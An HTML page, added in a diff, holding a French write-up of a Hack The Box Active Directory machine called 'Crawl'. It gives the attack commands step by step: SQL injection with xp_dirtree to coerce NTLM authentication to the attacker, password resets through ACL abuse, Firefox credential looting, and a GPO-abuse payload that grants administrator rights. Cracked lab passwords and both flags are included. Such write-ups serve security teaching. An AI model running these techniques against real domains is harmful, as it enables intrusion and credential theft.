@@ -1,0 +1,620 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CTF Write-up — Crawl</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&family=Space+Mono:ital,wght@0,400;0,700;1,400&display=swap');
+
+  :root {
+    --bg:       #0b0c10;
+    --surface:  #111318;
+    --card:     #161b22;
+    --border:   #1f2937;
+    --accent:   #00ffa3;
+    --accent2:  #ff4d6d;
+    --accent3:  #5e81f4;
+    --text:     #cdd6f4;
+    --muted:    #6b7280;
+    --tag-bg:   #1a2035;
+  }
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 17px;
+    line-height: 1.75;
+    min-height: 100vh;
+  }
+
+  body::before {
+    content: '';
+    position: fixed; inset: 0;
+    background-image: url("data:image/svg+xml,%3Csvg viewBox='0 0 200 200' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.85' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.03'/%3E%3C/svg%3E");
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  body::after {
+    content: '';
+    position: fixed; inset: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,163,0.012) 2px,
+      rgba(0,255,163,0.012) 4px
+    );
+    pointer-events: none;
+    z-index: 1;
+  }
+
+  .page-wrap {
+    position: relative;
+    z-index: 2;
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 3rem 2rem 6rem;
+  }
+
+  /* ── Header ── */
+  header {
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 2rem;
+    margin-bottom: 3rem;
+  }
+
+  .category-tag {
+    display: inline-block;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    letter-spacing: 0.18em;
+    text-transform: uppercase;
+    color: var(--accent);
+    background: rgba(0,255,163,0.08);
+    border: 1px solid rgba(0,255,163,0.25);
+    padding: 0.25rem 0.75rem;
+    border-radius: 2px;
+    margin-bottom: 1.2rem;
+  }
+
+  h1 {
+    font-family: 'Space Mono', monospace;
+    font-size: clamp(2rem, 5vw, 3.2rem);
+    font-weight: 700;
+    line-height: 1.1;
+    color: #fff;
+    letter-spacing: -0.02em;
+    margin-bottom: 1rem;
+  }
+
+  h1 span.hl { color: var(--accent); }
+
+  .meta-row {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 1.5rem;
+    margin-top: 1.25rem;
+  }
+
+  .meta-item {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    color: var(--muted);
+  }
+
+  .meta-item strong { color: var(--text); font-weight: 400; }
+
+  .chall-desc {
+    margin-top: 1.5rem;
+    padding: 1.25rem 1.5rem;
+    background: var(--card);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    font-style: italic;
+    color: #a0aec0;
+    font-size: 0.95rem;
+    line-height: 1.8;
+  }
+
+  /* ── Flag box ── */
+  .flag-box {
+    margin: 2.5rem 0;
+    padding: 1.5rem 2rem;
+    background: linear-gradient(135deg, rgba(0,255,163,0.07) 0%, rgba(94,129,244,0.07) 100%);
+    border: 1px solid rgba(0,255,163,0.3);
+    border-radius: 8px;
+    text-align: center;
+  }
+
+  .flag-box .flag-label {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    color: var(--accent);
+    margin-bottom: 0.6rem;
+  }
+
+  .flag-box .flag-value {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1.3rem;
+    color: #fff;
+    letter-spacing: 0.05em;
+    word-break: break-all;
+  }
+
+  .flag-box .flag-value .word { color: var(--accent); }
+
+  /* ── Section headings ── */
+  h2 {
+    font-family: 'Space Mono', monospace;
+    font-size: 1.35rem;
+    font-weight: 700;
+    color: #fff;
+    margin: 3rem 0 1.25rem;
+    display: flex;
+    align-items: center;
+    gap: 0.75rem;
+  }
+
+  h2::before {
+    content: '';
+    display: block;
+    width: 4px;
+    height: 1.4em;
+    border-radius: 2px;
+  }
+  h2.w1::before  { background: var(--accent); }
+  h2.w2::before  { background: var(--accent2); }
+  h2.w3::before  { background: var(--accent3); }
+  h2.w4::before  { background: #f9c74f; }
+  h2.intro::before { background: var(--muted); }
+
+  h3 {
+    font-family: 'Rajdhani', sans-serif;
+    font-weight: 700;
+    font-size: 1rem;
+    color: var(--muted);
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    margin: 1.75rem 0 0.6rem;
+  }
+
+  p { margin-bottom: 1rem; }
+
+  /* ── Steps ── */
+  .step-list {
+    list-style: none;
+    counter-reset: steps;
+    padding: 0;
+  }
+
+  .step-list li {
+    counter-increment: steps;
+    position: relative;
+    padding: 0.9rem 1.2rem 0.9rem 3.5rem;
+    margin-bottom: 0.6rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    font-size: 0.95rem;
+  }
+
+  .step-list li::before {
+    content: counter(steps, decimal-leading-zero);
+    position: absolute;
+    left: 1rem;
+    top: 50%;
+    transform: translateY(-50%);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.78rem;
+    color: var(--accent);
+    letter-spacing: 0.05em;
+  }
+
+  /* ── Image cards ── */
+  .img-card {
+    margin: 1.5rem 0;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    overflow: hidden;
+  }
+
+  .img-card img { width: 100%; display: block; }
+
+  .img-card figcaption {
+    padding: 0.7rem 1.1rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.76rem;
+    color: var(--muted);
+    border-top: 1px solid var(--border);
+    letter-spacing: 0.04em;
+  }
+
+  .img-card figcaption .fig-id { color: var(--accent); margin-right: 0.5rem; }
+
+  /* ── Code / mono ── */
+  code {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88em;
+    color: var(--accent);
+    background: rgba(0,255,163,0.06);
+    padding: 0.1em 0.4em;
+    border-radius: 3px;
+  }
+
+  .code-block {
+    background: #0d1117;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 1.1rem 1.4rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    color: #a6e3a1;
+    overflow-x: auto;
+    margin: 1rem 0;
+    line-height: 1.7;
+    white-space: pre;
+  }
+
+  .code-block .comment { color: var(--muted); }
+  .code-block .keyword { color: var(--accent3); }
+  .code-block .string  { color: #f9e2af; }
+  .code-block .number  { color: var(--accent2); }
+
+  /* ── Callout ── */
+  .callout {
+    display: flex;
+    gap: 1rem;
+    padding: 1rem 1.25rem;
+    border-radius: 6px;
+    margin: 1.25rem 0;
+    font-size: 0.93rem;
+  }
+
+  .callout.info { background: rgba(94,129,244,0.08);  border-left: 3px solid var(--accent3); }
+  .callout.warn { background: rgba(255,77,109,0.08);  border-left: 3px solid var(--accent2); }
+  .callout.tip  { background: rgba(0,255,163,0.07);   border-left: 3px solid var(--accent);  }
+
+  .callout-icon { font-size: 1.1rem; line-height: 1.75; flex-shrink: 0; }
+
+  /* ── Divider ── */
+  hr { border: none; border-top: 1px solid var(--border); margin: 2.5rem 0; }
+
+  /* ── Summary table ── */
+  .summary-table {
+    width: 100%;
+    border-collapse: collapse;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    margin: 1rem 0;
+  }
+
+  .summary-table th {
+    text-align: left;
+    padding: 0.6rem 1rem;
+    background: var(--tag-bg);
+    color: var(--muted);
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    font-weight: 400;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .summary-table td { padding: 0.7rem 1rem; border-bottom: 1px solid var(--border); color: var(--text); vertical-align: top; }
+  .summary-table tr:last-child td { border-bottom: none; }
+
+  .badge {
+    display: inline-block;
+    padding: 0.15rem 0.55rem;
+    border-radius: 3px;
+    font-size: 0.75rem;
+    font-family: 'Share Tech Mono', monospace;
+  }
+
+  .badge.green { background: rgba(0,255,163,0.12);  color: var(--accent);  border: 1px solid rgba(0,255,163,0.25); }
+  .badge.red   { background: rgba(255,77,109,0.12); color: var(--accent2); border: 1px solid rgba(255,77,109,0.25); }
+  .badge.blue  { background: rgba(94,129,244,0.12); color: var(--accent3); border: 1px solid rgba(94,129,244,0.25); }
+
+  /* ── Glow line separator ── */
+  .glow-sep {
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--accent), transparent);
+    margin: 3rem 0;
+    opacity: 0.4;
+  }
+
+  /* ── Math / highlight block ── */
+  .math-block {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    padding: 0.9rem 1.4rem;
+    margin: 1rem 0;
+    color: #b0c4f5;
+    line-height: 2;
+  }
+</style>
+</head>
+<body>
+<div class="page-wrap">
+
+  <!-- ══ HEADER ══ -->
+  <header>
+    <div class="category-tag">fullpwn · Active Directory</div>
+    <h1>Crawl<span class="hl">.</span></h1>
+
+    <div class="meta-row">
+      <span class="meta-item">Event <strong>HackTheBox</strong></span>
+      <span class="meta-item">Category <strong>fullpwn / Active Directory</strong></span>
+      <span class="meta-item">Cible <strong>10.129.2.157 · DC · MEGACORP / megacorp.local</strong></span>
+    </div>
+
+    <blockquote class="chall-desc">
+      Machine Active Directory unique faisant office de serveur web, de serveur MSSQL et de
+      <strong>contrôleur de domaine</strong> (hôte <code>DC</code>, domaine <code>MEGACORP</code> /
+      <code>megacorp.local</code>). Deux flags à capturer : <strong>user</strong> et <strong>root</strong>.
+      La chaîne part d'une SQLi dans l'application web « Crawl » pour aboutir à la compromission complète
+      du domaine via l'abus d'une GPO.
+    </blockquote>
+  </header>
+
+  <!-- ══ OVERVIEW ══ -->
+  <h2 class="intro">Overview</h2>
+
+  <p>
+    SQLi sur l'appli web « Crawl » (<code>/search.php</code>, backend MSSQL) → coercition de
+    l'authentification du compte de service SQL via <code>xp_dirtree</code> → capture/crack du NetNTLMv2 de
+    <code>MEGACORP\KPrice</code> → abus ACL BloodHound (KPrice <code>ForceChangePassword</code> sur
+    <code>LJones</code>) → reset du mot de passe de LJones → WinRM → <strong>user.txt</strong>.
+  </p>
+
+  <p>
+    Sur l'hôte, loot des identifiants Firefox de LJones (<code>logins.json</code> + <code>key4.db</code>,
+    déchiffrés avec firepwd) → mot de passe réutilisé par le compte privilégié <code>ljones_adm</code> →
+    celui-ci possède <code>GenericWrite</code>/<code>WriteDacl</code> sur une GPO liée à l'OU Domain
+    Controllers → <code>pygpoabuse</code> (tâche planifiée immédiate SYSTEM) → ajout de
+    <code>ljones_adm</code> aux Administrateurs locaux + lecture de <strong>root.txt</strong>.
+  </p>
+
+  <div class="callout info">
+    <span class="callout-icon">🧭</span>
+    <span>Kill-chain : <strong>SQLi → NetNTLMv2 KPrice</strong> → <strong>ACL KPrice→LJones</strong> →
+    <strong>user.txt</strong> → <strong>Firefox loot → ljones_adm</strong> → <strong>GPO abuse (SYSTEM)</strong>
+    → <strong>root.txt</strong>.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ RECON (bonus) ══ -->
+  <h2 class="w1">Reconnaissance</h2>
+
+  <p>
+    <code>nmap</code> : ports classiques de DC (53, 88, 135, 139, 389, 445, 464, 593, 636, 3268/3269, 9389,
+    49xxx) <strong>+ 80/tcp (http)</strong> et <strong>5985/tcp (WinRM)</strong>. Le port 1433 n'est pas
+    exposé : MSSQL n'est atteignable qu'indirectement, à travers l'application web.
+  </p>
+
+  <p>
+    Site « Crawl » sur le port 80, page <code>/search.php</code> prenant un paramètre <code>query</code> →
+    point d'injection.
+  </p>
+
+  <h3>Surface exposée</h3>
+
+<div class="code-block"><span class="comment"># Ports DC + web + WinRM</span>
+53,88,135,139,389,445,464,593,636,3268,3269,9389,49xxx   <span class="comment"># DC classique</span>
+80/tcp    http        <span class="comment">&lt;-- appli « Crawl » / search.php</span>
+5985/tcp  wsman       <span class="comment">&lt;-- WinRM</span>
+<span class="comment"># 1433/tcp (MSSQL) NON exposé — atteint seulement via l'appli web</span></div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ ACCÈS INITIAL ══ -->
+  <h2 class="w1">Accès initial — SQLi &amp; coercition MSSQL</h2>
+  <h3>SQLi → NetNTLMv2 de KPrice</h3>
+
+  <ol class="step-list">
+    <li><strong>SQLi</strong> sur <code>/search.php</code> (requêtes empilées / UNION, backend MSSQL),
+        testée via <code>sqli.sh</code> (modes <code>union</code> / <code>stack</code> / <code>raw</code>).</li>
+    <li>L'appli SQL tourne avec des droits suffisants pour appeler les procédures étendues. Plutôt que de
+        passer par <code>xp_cmdshell</code> (le compte de service n'est pas admin local), on utilise
+        <code>xp_dirtree \\&lt;attaquant&gt;\x</code> pour forcer le <strong>compte de service MSSQL
+        (<code>MEGACORP\KPrice</code>)</strong> à s'authentifier vers l'attaquant.</li>
+    <li><strong>Responder</strong> capture le NetNTLMv2 de <code>KPrice::MEGACORP:...</code>, cassé avec
+        <strong>hashcat</strong> → <code>KPrice : sunshine!@</code>.</li>
+    <li><code>KPrice</code> est un compte de domaine valide (SMB/LDAP OK) mais <strong>sans accès
+        WinRM</strong>.</li>
+  </ol>
+
+<div class="code-block"><span class="comment"># Coercition d'authentification via procédure étendue MSSQL (injectée)</span>
+EXEC master..xp_dirtree <span class="string">'\\10.10.14.x\x'</span>,<span class="number">1</span>,<span class="number">1</span>;
+
+<span class="comment"># Responder capture le NetNTLMv2, hashcat le casse</span>
+KPrice::MEGACORP:...   <span class="comment"># -&gt;</span>   KPrice : <span class="string">sunshine!@</span></div>
+
+  <div class="callout warn">
+    <span class="callout-icon">⚠️</span>
+    <span><code>xp_cmdshell</code> est inutilisable ici : le compte de service n'est pas administrateur local.
+    La coercition <code>xp_dirtree</code> ne demande que des droits d'exécution de la procédure étendue, pas
+    de privilège OS.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ MOUVEMENT LATÉRAL ══ -->
+  <h2 class="w2">Mouvement latéral — Abus ACL vers user.txt</h2>
+  <h3>KPrice → LJones → WinRM</h3>
+
+  <ol class="step-list">
+    <li>Collecte <strong>BloodHound</strong> avec KPrice ; <code>analyze_bh.py</code> met en évidence que
+        <strong>KPrice possède <code>GenericWrite</code> + <code>ForceChangePassword</code> sur
+        <code>LJones</code></strong>.</li>
+    <li>Reset du mot de passe de LJones :
+        <code>net rpc password 'LJones' 'Pwned123!' -U 'MEGACORP\KPrice%sunshine!@'</code>.</li>
+    <li><code>LJones</code> est membre de <strong>Remote Management Users</strong> → <strong>evil-winrm</strong>
+        → <strong>user.txt</strong>.</li>
+  </ol>
+
+<div class="code-block"><span class="comment"># Abus ForceChangePassword (KPrice -&gt; LJones)</span>
+net rpc password <span class="string">'LJones'</span> <span class="string">'Pwned123!'</span> -U <span class="string">'MEGACORP\KPrice%sunshine!@'</span>
+
+<span class="comment"># LJones ∈ Remote Management Users -&gt; WinRM</span>
+evil-winrm -i 10.129.2.157 -u LJones -p <span class="string">'Pwned123!'</span>   <span class="comment"># -&gt; user.txt</span></div>
+
+  <!-- ══ FLAG USER ══ -->
+  <div class="flag-box">
+    <div class="flag-label">✓ Flag user capturé</div>
+    <div class="flag-value">HTB{<span class="word">crawl1ng_thr09ugh_d3m_l1nks_4_pr0f1t5</span>}</div>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ ESCALADE ══ -->
+  <h2 class="w3">Escalade — Loot Firefox vers ljones_adm</h2>
+  <h3>Déchiffrement des identifiants &amp; réutilisation</h3>
+
+  <ol class="step-list">
+    <li>Sur l'hôte, loot du profil Firefox de LJones
+        (<code>...\AppData\Roaming\Mozilla\Firefox\Profiles\55of47z7.default-release\logins.json</code> +
+        <code>key4.db</code>), exfiltré en base64 puis déchiffré avec <strong>firepwd</strong> → identifiant
+        enregistré pour <code>https://mail.megacorp.local</code> : <code>ljones : E6Sm38pWe</code>.</li>
+    <li>Ce mot de passe est <strong>réutilisé par le compte privilégié <code>ljones_adm</code></strong> →
+        <code>ljones_adm : E6Sm38pWe</code> valide (SMB/LDAP).</li>
+  </ol>
+
+<div class="code-block"><span class="comment"># Profil Firefox de LJones</span>
+...\Mozilla\Firefox\Profiles\55of47z7.default-release\logins.json + key4.db
+
+<span class="comment"># firepwd déchiffre logins.json avec key4.db</span>
+https://mail.megacorp.local   ljones : <span class="string">E6Sm38pWe</span>
+
+<span class="comment"># Réutilisation du mot de passe par le compte privilégié</span>
+ljones_adm : <span class="string">E6Sm38pWe</span>   <span class="comment"># valide (SMB/LDAP)</span></div>
+
+  <div class="callout tip">
+    <span class="callout-icon">🔑</span>
+    <span>La réutilisation de mot de passe entre <code>ljones</code> (compte utilisateur, mail) et
+    <code>ljones_adm</code> (compte d'administration) est le pivot décisif vers les droits GPO.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ DA / ROOT ══ -->
+  <h2 class="w4">Domain Admin / Root — Abus de GPO</h2>
+  <h3>GPO abuse → SYSTEM sur le DC</h3>
+
+  <ol class="step-list">
+    <li>BloodHound/LDAP : <strong><code>ljones_adm</code> a <code>GenericWrite</code>/<code>WriteDacl</code>
+        sur la GPO <code>{FE6714B9-A7F2-4D0E-B153-C305A81A2713}</code></strong>, liée à
+        <code>OU=Domain Controllers,DC=MEGACORP,DC=LOCAL</code> (donc appliquée au DC lui-même).</li>
+    <li><strong>Abus de GPO</strong> avec <code>pygpoabuse</code>
+        (<code>MEGACORP/ljones_adm:E6Sm38pWe -gpo-id FE6714B9-... -taskname upd1</code>) : création d'une
+        <strong>tâche planifiée immédiate exécutée en tant que <code>NT AUTHORITY\SYSTEM</code></strong> sur
+        le DC, lançant <code>payload.cmd</code>.</li>
+    <li><code>payload.cmd</code> (en SYSTEM) : dump de <code>root.txt</code> et <strong>ajout de
+        <code>MEGACORP\ljones_adm</code> aux Administrateurs locaux</strong> du DC.</li>
+    <li><code>ljones_adm</code> étant désormais administrateur → <strong>evil-winrm</strong> →
+        <strong>root.txt</strong> (lu en tant que SYSTEM). Compromission complète du domaine.</li>
+  </ol>
+
+<div class="code-block"><span class="comment"># GPO vulnérable, liée à l'OU Domain Controllers (s'applique au DC)</span>
+GPO {FE6714B9-A7F2-4D0E-B153-C305A81A2713}
+  ljones_adm : GenericWrite / WriteDacl
+
+<span class="comment"># pygpoabuse : tâche planifiée immédiate en SYSTEM</span>
+pygpoabuse MEGACORP/ljones_adm:E6Sm38pWe -gpo-id FE6714B9-... -taskname upd1
+
+<span class="comment"># payload.cmd (contexte SYSTEM)</span>
+whoami
+type C:\Users\Administrator\Desktop\root.txt
+net localgroup Administrators MEGACORP\ljones_adm /add</div>
+
+  <div class="callout info">
+    <span class="callout-icon">📌</span>
+    <span>La GPO ciblant l'OU <strong>Domain Controllers</strong>, la tâche planifiée immédiate s'exécute
+    directement sur le DC en <code>NT AUTHORITY\SYSTEM</code> : c'est l'équivalent d'une prise de contrôle
+    totale du domaine.</span>
+  </div>
+
+  <!-- ══ FLAG ROOT ══ -->
+  <div class="flag-box">
+    <div class="flag-label">✓ Flag root capturé</div>
+    <div class="flag-value">HTB{<span class="word">gp0_p3rm_abu53_ftw!</span>}</div>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ SUMMARY ══ -->
+  <h2 class="intro">Résumé de la kill-chain</h2>
+
+  <table class="summary-table">
+    <tr><th>Étape</th><th>Primitive</th><th>Résultat</th></tr>
+    <tr>
+      <td>Accès initial</td>
+      <td><span class="badge blue">SQLi + xp_dirtree</span></td>
+      <td>NetNTLMv2 KPrice capturé &amp; cracké (<code>sunshine!@</code>)</td>
+    </tr>
+    <tr>
+      <td>Mouvement latéral</td>
+      <td><span class="badge blue">ACL ForceChangePassword</span></td>
+      <td>Reset LJones → WinRM → <span class="badge green">user.txt</span></td>
+    </tr>
+    <tr>
+      <td>Escalade</td>
+      <td><span class="badge blue">Loot Firefox + réutilisation</span></td>
+      <td>ljones_adm compromis (<code>E6Sm38pWe</code>)</td>
+    </tr>
+    <tr>
+      <td>Domain Admin / Root</td>
+      <td><span class="badge blue">GPO abuse (pygpoabuse)</span></td>
+      <td>Tâche SYSTEM → admin local → <span class="badge red">root.txt</span></td>
+    </tr>
+  </table>
+
+  <!-- ══ FLAGS récap ══ -->
+  <h2 class="intro">Flags</h2>
+
+  <table class="summary-table">
+    <tr><th>Flag</th><th>Valeur</th><th>Vecteur</th></tr>
+    <tr>
+      <td><span class="badge green">user.txt</span></td>
+      <td><code>HTB{crawl1ng_thr09ugh_d3m_l1nks_4_pr0f1t5}</code></td>
+      <td>evil-winrm en tant que <code>LJones</code></td>
+    </tr>
+    <tr>
+      <td><span class="badge red">root.txt</span></td>
+      <td><code>HTB{gp0_p3rm_abu53_ftw!}</code></td>
+      <td>abus de GPO → SYSTEM / <code>ljones_adm</code> admin</td>
+    </tr>
+  </table>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ FILES ══ -->
+  <h2 class="intro">Fichiers clés</h2>
+
+  <table class="summary-table">
+    <tr><th>Fichier</th><th>Rôle</th></tr>
+    <tr><td><code>sqli.sh</code></td><td>Wrapper curl pour envoyer les payloads SQLi à <code>http://$TARGET/search.php</code> (modes <code>union</code> = <code>UNION SELECT</code>, <code>stack</code> = requêtes empilées, <code>raw</code> = requête brute). Cible par défaut 10.129.2.157.</td></tr>
+    <tr><td><code>kp_sql.ps1</code></td><td>Exécute <code>sqlcmd</code> en tant que <code>MEGACORP\KPrice</code> contre l'instance <code>.\INTERNAL</code> pour vérifier le login effectif et l'appartenance au rôle <code>sysadmin</code> (<code>SUSER_SNAME()</code>, <code>IS_SRVROLEMEMBER('sysadmin')</code>, <code>@@SERVERNAME</code>). Reconnaissance du contexte SQL.</td></tr>
+    <tr><td><code>r3.ps1</code> → <code>r7.ps1</code></td><td>Série de tentatives pour exécuter du code en tant que <code>KPrice</code> sur l'hôte : <code>runas /netonly</code> + tâche <code>at</code>/Schedule (r3/r4), enregistrement de tâche planifiée via COM <code>Schedule.Service</code> (r5), <code>Start-Process -Credential</code> et <code>ProcessStartInfo</code>/CreateProcessWithLogonW en testant le service <code>seclogon</code> (r6), énumération des privilèges du token et test de <code>CreateProcessWithLogonW</code> pour les trois comptes <code>LJones</code>/<code>ljones_adm</code>/<code>KPrice</code> (r7). Expérimentations de pivot/escalade.</td></tr>
+    <tr><td><code>payload.cmd</code></td><td>Charge utile déclenchée par la tâche planifiée de la GPO (contexte SYSTEM) : <code>whoami</code>, lecture de <code>C:\Users\Administrator\Desktop\root.txt</code>, et <code>net localgroup Administrators MEGACORP\ljones_adm /add</code>.</td></tr>
+    <tr><td><code>analyze_bh.py</code></td><td>Analyseur hors-ligne des JSON BloodHound (<code>/root/bh/*.json</code>) : résout le SID de KPrice, ses groupes, ses <strong>ACE sortantes (droits DEPUIS KPrice)</strong>, les utilisateurs intéressants (<code>dontreqpreauth</code>/AS-REP, <code>admincount</code>, désactivés) et les membres des groupes privilégiés. Sert à cartographier l'arête KPrice→LJones et à repérer les droits GPO.</td></tr>
+    <tr><td><code>logins.json</code></td><td>Export des identifiants enregistrés Firefox (<code>mail.megacorp.local</code>) récupéré dans le profil de LJones ; déchiffré avec firepwd + <code>key4.db</code> → mot de passe <code>E6Sm38pWe</code>, réutilisé par <code>ljones_adm</code>.</td></tr>
+  </table>
+
+  <hr>
+
+</div>
+</body>
+</html>
